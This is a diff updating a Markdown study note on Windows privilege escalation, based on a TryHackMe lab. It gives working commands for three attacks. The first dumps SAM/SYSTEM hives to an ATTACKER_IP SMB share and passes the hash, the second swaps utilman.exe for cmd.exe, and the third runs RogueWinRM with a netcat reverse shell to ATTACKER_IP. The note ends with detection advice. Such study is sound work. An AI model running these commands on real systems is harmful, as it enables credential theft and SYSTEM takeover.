@@ -1,107 +1,158 @@
 ---
 title: "Abusing Windows Privileges"
 created: 2026-03-11
+updated: 2026-12-24
 type: technique
 tags: [privesc, technique, windows]
 ---
 
-Privileges are rights that an account has to perform specific system-related tasks. These tasks can be as simple as the privilege to shut down the machine up to privileges to bypass some DACL-based access controls.
-# Using SeBackup and SeRestore Privileges to Dump Password Hashes
+Privileges are rights an account holds to perform system-wide actions, from shutting down the machine to reading every file on it. Some of them bypass DACL checks, so holding one is close to being SYSTEM already. The full list of dangerous ones is in [[Windows Tokens]].
 
-We can Dump sensitive data (like SAM and SYSTEM registry hives) to extract password hashes then perform pass-the-hash to login.
+Start with what you have:
 
-Suppose we have an account with SeBackup and SeRestore Privileges, we start by saving the following registry hives
-
-```
-reg save hklm\system <location>
-reg save hklm\sam <location>
+```cmd
+whoami /priv
 ```
 
-Now we can copy files to our machine, using smb, we need to open a public share on our machine:
+A privilege shown as **Disabled** still counts. The tool that uses it only has to enable it first.
+
+### When a privilege is missing: UAC
+
+An administrator gets **two** tokens at logon, and every normal program runs with the weaker one. `whoami /priv` in an ordinary prompt then shows a short list, although the account has far more.
+
+![UAC gives an administrator two linked tokens at logon. The filtered one starts explorer.exe and every normal program. The full one is used only after an elevation](../../Attachments/figures/uac-split-token.svg)
+
+So check the group first with `whoami /groups`. If `BUILTIN\Administrators` is listed as deny only, you hold the filtered token: this is a UAC question, not a missing right.
+
+Windows 11 can replace this model with **Administrator protection**. An elevation then runs under a separate, hidden administrator account whose token is destroyed when the program ends, and nothing is elevated silently. It is off by default, but part of Microsoft's security baselines since October 2026.
+
+---
+
+## SeBackup and SeRestore: Dump Password Hashes
+
+**SeBackupPrivilege** grants read access to any file regardless of its ACL, and it is what `reg save` needs to export registry hives. **SeRestorePrivilege** is the write equivalent. Members of **Backup Operators** hold both. The goal here is to copy the SAM and SYSTEM hives, extract the local hashes offline, and pass the administrator's hash.
+
+![Copying the SAM and SYSTEM hives with SeBackupPrivilege: reg save reads both despite the file permissions, SYSTEM supplies the boot key, and the hashes are decrypted offline](../../Attachments/figures/sebackup-hive-copy.svg)
+
+**1. Save the hives on the target.** Add SECURITY too, since it holds LSA secrets and cached domain logons:
+
+```cmd
+reg save hklm\system C:\Users\Public\sys.save
+reg save hklm\sam C:\Users\Public\sam.save
+reg save hklm\security C:\Users\Public\sec.save
+```
+
+**2. Start an SMB share on the attacker machine:**
 
 ```bash
-mkdir share
-python3.9 /opt/impacket/examples/smbserver.py -smb2support -username <username> -password <password> public share
+mkdir loot
+smbserver.py -smb2support -username <username> -password <password> drop loot
 ```
 
-Then, we transfer files to our public share using the following commands:
+**3. Copy the hives over:**
 
-```
-copy C:\Users\THMBackup\sam.hive \\ATTACKER_IP\public\
-copy C:\Users\THMBackup\system.hive \\ATTACKER_IP\public\
+```cmd
+net use \\ATTACKER_IP\drop /user:<username> <password>
+copy C:\Users\Public\*.save \\ATTACKER_IP\drop\
 ```
 
-Now, we need to extract password hashes using the following command:
+**4. Extract the hashes:**
 
 ```bash
-python3.9 /opt/impacket/examples/secretsdump.py -sam sam.hive -system system.hive LOCAL
+secretsdump.py -sam loot/sam.save -system loot/sys.save -security loot/sec.save LOCAL
 ```
 
-Finally, we try to perform a Pass-the-Hash attack to access the target machine with SYSTEM privileges:
+Delete the hive copies on the target when you are done, because any local user can read `C:\Users\Public`.
+
+**5. Pass the hash.** The leading colon matters, because the format is `LMHASH:NTHASH` and the LM half can be empty:
 
 ```bash
-python3.9 /opt/impacket/examples/psexec.py -hashes <hash> administrator@<target-ip>
+psexec.py -hashes :<nthash> administrator@<target-ip>
 ```
 
-# Using SeTakeOwnership to Replace utilman.exe with cmd.exe
+This works for the built-in Administrator (RID 500). Other local administrators get a filtered token over the network unless `LocalAccountTokenFilterPolicy` is set to 1.
 
-The SeTakeOwnership privilege allows you to take ownership of any file, enabling actions like replacing system executables with malicious payloads.
+On a **domain controller** this is worse: Backup Operators there can read and replace any file on the DC, so Microsoft counts them as service administrators.
 
-Suppose we have an account with SeTakeOwnership Privilege, we simply takedown the ownership of utilman.exe:
+---
 
-```
+## SeTakeOwnership: Replace utilman.exe
+
+**SeTakeOwnershipPrivilege** lets you become the owner of any object, and an owner can change its permissions. `utilman.exe` is a good target: it is the Ease of Access button on the logon screen, and it runs as SYSTEM.
+
+```cmd
 takeown /f C:\Windows\System32\Utilman.exe
-```
-
-Now we give full permissions to our stolen exe:
-
-```
 icacls C:\Windows\System32\Utilman.exe /grant <username>:F
 ```
 
-Finally, we replace utilman.exe with cmd.exe
+Taking ownership alone gives no access. The `icacls` line is what grants it. Keep a copy, then replace the file:
 
+```cmd
+copy C:\Windows\System32\Utilman.exe C:\Windows\System32\Utilman.bak
+copy /y C:\Windows\System32\cmd.exe C:\Windows\System32\Utilman.exe
 ```
-copy cmd.exe utilman.exe
-```
 
- After this step we can simply lock the screen and click Ease of Access to get cmd.exe with SYSTEM privileges.
+Lock the screen and click **Ease of Access**. It opens a command prompt as SYSTEM.
 
-# Using SeImpersonate / SeAssignPrimaryToken with RogueWinRM Exploit
+This changes a system file, so restore it afterwards and note it in the report. It is also well known (ATT&CK **T1546.008**, Accessibility Features) and commonly detected.
 
-The SeImpersonate and SeAssignPrimaryToken privileges allow a process to impersonate other users, enabling SYSTEM-level access via exploitation tools like RogueWinRM.
+---
 
-Assume we have access to an IIS web shell on `http://TARGET_IP/`, and this account holds the `SeImpersonate` privilege.
+## SeImpersonate and SeAssignPrimaryToken: RogueWinRM
 
-First, let's start a listener on 4442:
+Both privileges let a process run code as another user once that user has authenticated to it. Service accounts such as `LOCAL SERVICE`, and the IIS application pool identities, have them by default. The attack is always the same: make a SYSTEM process authenticate to you, then impersonate it.
+
+**RogueWinRM** uses BITS for that:
+
+1. Any user can start the **BITS** service, which runs as SYSTEM.
+2. When it starts, BITS connects to port **5985**, the WinRM port, and authenticates.
+3. If the real WinRM service isn't running, the port is free, so a fake one can listen there.
+4. The fake service captures the SYSTEM authentication, and `SeImpersonatePrivilege` turns it into a SYSTEM process.
+
+![RogueWinRM: you listen on port 5985 and start BITS, BITS connects as SYSTEM and authenticates, and SeImpersonatePrivilege turns that logon into a SYSTEM process](../../Attachments/figures/seimpersonate-roguewinrm.svg)
+
+**Requires** that WinRM isn't running. That is the default on Windows 10, but not on Windows Server 2019, where WinRM is already using the port.
+
+Say you have a web shell on IIS, running as the application pool account. Start a listener:
 
 ```bash
-nc -lvp 4442
+nc -lvnp 7443
 ```
 
-Next we try to upload RogueWinRM Exploit to the target system.
+Upload `RogueWinRM.exe` and `nc64.exe` to a writable folder, then run:
 
-Now, from the web shell, we run the following command to trigger the RogueWinRM exploit.
-
-```
-C:\tools\RogueWinRM\RogueWinRM.exe -p "C:\tools\nc64.exe" -a "-e cmd.exe ATTACKER_IP 4442"
+```cmd
+C:\Windows\Temp\RogueWinRM.exe -p "C:\Windows\Temp\nc64.exe" -a "-e cmd.exe ATTACKER_IP 7443"
 ```
 
-### Exploit Workflow
+Where WinRM is in use, choose another tool that abuses the same privilege, such as PrintSpoofer or GodPotato. See [[Windows AD Privilege Escalation]].
 
-When the **BITS** service starts (which can be triggered by any user), it automatically makes a connection to port **5985** (the default WinRM port).
+---
 
-Normally, **BITS** runs under **SYSTEM** privileges, which means it can access and manage system-level resources.
+## Detection and Mitigation
 
-If WinRM is not already running on port **5985**, an attacker can start a **RogueWinRM** service (a fake WinRM service) on the same port, this rogue service will listen for incoming connections on port **5985** and respond as if it were the legitimate WinRM service.
+- **Group membership** — keep Backup Operators empty (it is by default), and review who holds these rights under *User Rights Assignment*
+- **Hive exports** — alert on `reg save` against `SAM`, `SYSTEM` or `SECURITY`, and on new files that look like hives
+- **Privileged logons** — event **4672** lists the sensitive privileges a new logon received, these included. Filter out SYSTEM and the service accounts, which log it all the time
+- **System files** — alert on writes to `utilman.exe`, `sethc.exe` and the other accessibility binaries (ATT&CK **T1546.008**)
+- **Service accounts** — watch for `cmd.exe` or `powershell.exe` as a child of `w3wp.exe`
 
-The **BITS** service connects to the attacker’s rogue WinRM service on port **5985** (just like it would connect to a legitimate WinRM service) and **BITS** attempts to authenticate to this rogue service with **SYSTEM** privileges, as that's the account under which it is running.
+---
 
-When the attacker’s rogue WinRM service receives the connection from the BITS service, it can now leverage the **SeImpersonate** privilege if the attacker has it.
+## Related Notes
 
-Using **SeImpersonate**, the attacker can impersonate the **SYSTEM** account (the account under which BITS is running).
-
-## Related
-
+- [[Windows Tokens]] — what the privileges mean, and impersonation levels
 - [[IIS Attacks]] — landing a shell on IIS gives you `SeImpersonatePrivilege` by default via the Application Pool identity, the usual entry point to this privilege class
 - [[Windows AD Privilege Escalation]] — JuicyPotato/RoguePotato/PrintSpoofer, the other tools abusing this same privilege
+- [[Windows Services]]
+
+## References
+
+- [Microsoft Learn: Privilege Constants](https://learn.microsoft.com/en-us/windows/win32/secauthz/privilege-constants)
+- [RogueWinRM: usage and requirements](https://github.com/antonioCoco/RogueWinRM)
+- [Microsoft Learn: How User Account Control works](https://learn.microsoft.com/en-us/windows-server/security/user-account-control/how-user-account-control-works)
+- [Microsoft, archived blog: User Account Control and split tokens](https://learn.microsoft.com/en-us/archive/blogs/mithuns/user-account-control-and-split-tokens)
+- [Microsoft Learn: Administrator protection](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/administrator-protection/)
+- [Microsoft Learn: Active Directory security groups](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/understand-security-groups)
+- [Microsoft Learn: Event 4672](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4672)
+- Based on: TryHackMe, [*Windows Privilege Escalation*](https://tryhackme.com/room/windowsprivesc20)
